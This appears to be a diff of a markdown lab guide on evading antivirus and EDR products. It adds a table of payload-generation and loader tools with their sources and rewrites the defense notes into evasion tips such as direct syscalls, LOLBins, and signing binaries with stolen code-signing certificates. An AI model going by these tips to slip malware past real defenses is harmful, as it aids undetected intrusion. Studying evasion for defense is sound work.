-| `API Monitor` | Monitor API calls for hooks |
+| Tool | Purpose | Source |
+|---|---|---|
+| `msfvenom` | Payload generation (x86/x64 raw, C, Python, PS) | Metasploit |
+| `Donut` | .NET assemblies to position-independent shellcode | `github.com/TheWover/donut` |
+| `ScareCrow` | EDR-evading loader generation (syscalls + ETW bypass) | `github.com/optiv/ScareCrow` |
+| `Freeze` | Payload creation with suspended process injection | `github.com/optiv/Freeze` |
+| `PE-Sieve` | Detect process injection and hollowing | `github.com/hasherezade/pe-sieve` |
+| `Alaris` | DLL side-loading payload generator | `github.com/cribdragg3r/Alaris` |
 
 ---
 
 ## Defense Notes
 
-- **Modern EDR** (CrowdStrike, SentinelOne) uses behavioral + ML + kernel callbacks — harder to bypass than signature-based AV
-- **Sysmon + ETW** provides deep telemetry — patching ETW requires kernel access
-- **Indirect syscalls** bypass userland hooks but kernel callbacks still fire
-- **The best evasion is operational:**
-  - Use signed binaries (LOLBins)
-  - Use PowerShell without AMSI (or .NET)
-  - Blend in with normal traffic patterns
-- After this lab: check your own Defender with `Get-MpComputerStatus | select AM*
+- **Modern EDR** (CrowdStrike, SentinelOne, MDE) uses behavioral ML + kernel callbacks — harder to bypass than signature-based AV
+- **Sysmon + ETW** provides deep telemetry — even when you patch userland ETW, kernel ETW (Microsoft-Windows-Threat-Intelligence) can't be bypassed from userland
+- **Direct syscalls** bypass userland API hooks (ntdll.dll patch) but kernel callbacks registered by EDR drivers still fire
+- **The best evasion is operational**:
+  - Sign your binaries (stolen or purchased code-signing certs)
+  - LOLBins (Living Off the Land Binaries) — use what's already on the system
+  - Blend in with normal traffic patterns, normal process trees, normal working hours
+  - Use trusted infrastructure (CDNs, cloud services)
+- After this lab: test against Windows Defender in a VM with both encrypted and unencrypted payloads; observe the difference
